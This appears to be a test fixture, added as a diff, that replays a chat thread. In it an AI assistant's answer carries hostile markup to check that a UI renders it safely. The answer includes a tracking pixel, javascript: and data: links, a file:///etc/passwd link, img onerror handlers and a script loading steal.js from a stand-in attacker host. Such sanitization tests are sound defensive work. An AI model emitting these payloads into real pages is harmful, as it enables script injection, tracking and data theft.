@@ -1,0 +1,207 @@
+{
+ "about": "An answer repeating hostile content: a remote image, safe and unsafe links, inline HTML, and HTML with remote scripts and images inside a highlighted fence.",
+ "note": "The page must make no request to any of these hosts, render no image, and link only the http(s) and mailto destinations.",
+ "frames": [
+  {
+   "at": 0,
+   "frame": {
+    "type": "thread.snapshot",
+    "threadId": "t_demo1",
+    "seq": 0,
+    "thread": {
+     "id": "t_demo1",
+     "owner": "owner@example.com",
+     "name": "Robin",
+     "title": "Summarize the vendor page",
+     "machine": "hub",
+     "sshUser": "dev",
+     "cwd": "/home/dev/projects/demo",
+     "branch": "main",
+     "agent": "claude",
+     "model": "claude-opus-5-5",
+     "permMode": "supervised",
+     "nativeOpened": true,
+     "status": "idle",
+     "lastSeq": 0,
+     "contextTokens": 41200,
+     "contextWindow": 200000,
+     "createdAt": 1764655200000,
+     "updatedAt": 1764655200000
+    },
+    "runs": [],
+    "items": [],
+    "requests": []
+   }
+  },
+  {
+   "at": 0,
+   "frame": {
+    "type": "thread.synced",
+    "threadId": "t_demo1",
+    "seq": 0
+   }
+  },
+  {
+   "at": 200,
+   "frame": {
+    "type": "thread.event",
+    "threadId": "t_demo1",
+    "seq": 1,
+    "event": {
+     "kind": "item",
+     "payload": {
+      "id": "u1",
+      "threadId": "t_demo1",
+      "runId": "r_1",
+      "pos": 1000000,
+      "type": "user_message",
+      "status": "completed",
+      "payload": {
+       "text": "Summarize the vendor page.",
+       "intent": "turn",
+       "sender": {
+        "kind": "human",
+        "login": "owner@example.com"
+       }
+      },
+      "updatedAt": 1764655200200
+     }
+    }
+   }
+  },
+  {
+   "at": 250,
+   "frame": {
+    "type": "thread.event",
+    "threadId": "t_demo1",
+    "seq": 2,
+    "event": {
+     "kind": "run",
+     "payload": {
+      "id": "r_1",
+      "threadId": "t_demo1",
+      "ordinal": 1,
+      "userItemId": "u1",
+      "status": "running",
+      "origin": "human",
+      "hop": 0,
+      "requestedAt": 1764655200000,
+      "startedAt": 1764655200250
+     }
+    }
+   }
+  },
+  {
+   "at": 260,
+   "frame": {
+    "type": "thread.event",
+    "threadId": "t_demo1",
+    "seq": 3,
+    "event": {
+     "kind": "thread",
+     "payload": {
+      "id": "t_demo1",
+      "owner": "owner@example.com",
+      "name": "Robin",
+      "title": "Summarize the vendor page",
+      "machine": "hub",
+      "sshUser": "dev",
+      "cwd": "/home/dev/projects/demo",
+      "branch": "main",
+      "agent": "claude",
+      "model": "claude-opus-5-5",
+      "permMode": "supervised",
+      "nativeOpened": true,
+      "status": "running",
+      "lastSeq": 3,
+      "contextTokens": 41200,
+      "contextWindow": 200000,
+      "createdAt": 1764655200000,
+      "updatedAt": 1764655200260,
+      "activeRunId": "r_1"
+     }
+    }
+   }
+  },
+  {
+   "at": 560,
+   "frame": {
+    "type": "thread.event",
+    "threadId": "t_demo1",
+    "seq": 4,
+    "event": {
+     "kind": "item",
+     "payload": {
+      "id": "claude:msg_09:text:0",
+      "threadId": "t_demo1",
+      "runId": "r_1",
+      "pos": 1000100,
+      "type": "assistant_message",
+      "status": "completed",
+      "payload": {
+       "text": "The page repeats some things you should not trust:\n\n![tracking pixel](https://tracker.example/pixel.png?u=owner)\n\nLinks: [the docs](https://docs.example/guide), [mail us](mailto:help@example.com), [run me](javascript:alert(1)), [data](data:text/html,<script>alert(2)</script>), [local file](file:///etc/passwd).\n\nInline HTML: <img src=\"https://evil.example/x.png\" onerror=\"alert(3)\"> and <script>alert(4)</script>.\n\n```html\n<script src=\"https://evil.example/steal.js\"></script>\n<img src=\"https://evil.example/y.png\" onerror=\"alert(5)\">\n<a href=\"javascript:alert(6)\">click</a>\n```",
+       "final": true
+      },
+      "startedAt": 1764655200300,
+      "completedAt": 1764655200600,
+      "updatedAt": 1764655200560
+     }
+    }
+   }
+  },
+  {
+   "at": 610,
+   "frame": {
+    "type": "thread.event",
+    "threadId": "t_demo1",
+    "seq": 5,
+    "event": {
+     "kind": "run",
+     "payload": {
+      "id": "r_1",
+      "threadId": "t_demo1",
+      "ordinal": 1,
+      "userItemId": "u1",
+      "status": "completed",
+      "origin": "human",
+      "hop": 0,
+      "requestedAt": 1764655200000,
+      "startedAt": 1764655200250,
+      "completedAt": 1764655200700
+     }
+    }
+   }
+  },
+  {
+   "at": 620,
+   "frame": {
+    "type": "thread.event",
+    "threadId": "t_demo1",
+    "seq": 6,
+    "event": {
+     "kind": "thread",
+     "payload": {
+      "id": "t_demo1",
+      "owner": "owner@example.com",
+      "name": "Robin",
+      "title": "Summarize the vendor page",
+      "machine": "hub",
+      "sshUser": "dev",
+      "cwd": "/home/dev/projects/demo",
+      "branch": "main",
+      "agent": "claude",
+      "model": "claude-opus-5-5",
+      "permMode": "supervised",
+      "nativeOpened": true,
+      "status": "idle",
+      "lastSeq": 6,
+      "contextTokens": 41200,
+      "contextWindow": 200000,
+      "createdAt": 1764655200000,
+      "updatedAt": 1764655200620
+     }
+    }
+   }
+  }
+ ]
+}
